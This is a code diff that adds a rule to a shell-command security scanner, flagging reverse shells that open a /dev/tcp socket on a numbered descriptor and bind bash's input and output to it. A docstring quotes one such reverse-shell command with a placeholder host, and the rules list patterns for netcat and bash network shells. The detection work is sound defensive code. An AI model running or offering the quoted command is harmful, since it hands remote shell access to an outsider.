@@ -254,6 +254,64 @@ def _socket_stdio(args: list[str]) -> bool:
     return bool(stdin and stdin.startswith("socket:") and descriptors.get(1) == stdin)
 
 
+def _fd_socket_shell(command: _Command) -> bool:
+    """Reverse shell split across an exec FD, e.g.
+    `exec 5<>/dev/tcp/host/port; bash -i >&5 <&5`.
+
+    Here the socket is opened onto a numbered file descriptor by one command and
+    the shell's stdio is duplicated from/to that descriptor by another, so the
+    direct `/dev/tcp` redirect `_bash_socket` looks for never sits on the shell.
+    """
+    commands = _shell_commands(command)
+    socket_fds: set[int] = set()
+    for args, _ in commands:
+        index = 0
+        while index < len(args):
+            opener = re.fullmatch(r"([0-9]+)(?:<>|<|>)", args[index])
+            if opener and index + 1 < len(args):
+                target = args[index + 1]
+                socket = re.fullmatch(r"/dev/tcp/[^/\s]+/([0-9]+)", target)
+                if socket and 0 < int(socket.group(1)) <= 65535:
+                    socket_fds.add(int(opener.group(1)))
+                index += 2
+                continue
+            index += 1
+    if not socket_fds:
+        return False
+    for args, _ in commands:
+        if not args or _basename(args[0]) not in _SHELLS:
+            continue
+        if any(arg in _HELP for arg in args[1:]):
+            continue
+        if _stdio_bound_to_fd(args[1:], socket_fds):
+            return True
+    return False
+
+
+def _stdio_bound_to_fd(args: list[str], socket_fds: set[int]) -> bool:
+    """True when both stdin and stdout are duplicated from a socket descriptor."""
+    bound = {0: False, 1: False}
+    index = 0
+    while index < len(args):
+        redirect = re.fullmatch(r"([0-9]*)(>&|<&|<>|>>|>|<)", args[index])
+        if redirect is None:
+            index += 1
+            continue
+        index += 1
+        if index >= len(args):
+            break
+        target = args[index]
+        index += 1
+        explicit_fd, operation = redirect.groups()
+        fd = int(explicit_fd) if explicit_fd else (0 if operation.startswith("<") else 1)
+        if operation in {">&", "<&"} and target.isdecimal() and int(target) in socket_fds:
+            if fd in bound:
+                bound[fd] = True
+            if operation == ">&" and not explicit_fd:
+                bound[1] = True
+    return bound[0] and bound[1]
+
+
 def _netcat(command: _Command) -> bool:
     if command.family not in {"nc", "ncat", "netcat"} or any(a in _HELP for a in command.argv[1:]):
         return False
@@ -963,6 +1021,14 @@ _RULES = (
         "critical",
         "network_shell",
         _bash_socket,
+    ),
+    _CommandRule(
+        "BASH_FD_SOCKET_SHELL_V1",
+        "Shell stdio bound to an exec-opened TCP file descriptor",
+        90,
+        "critical",
+        "network_shell",
+        _fd_socket_shell,
     ),
     _CommandRule(
         "NETCAT_EXEC_SHELL_V1",
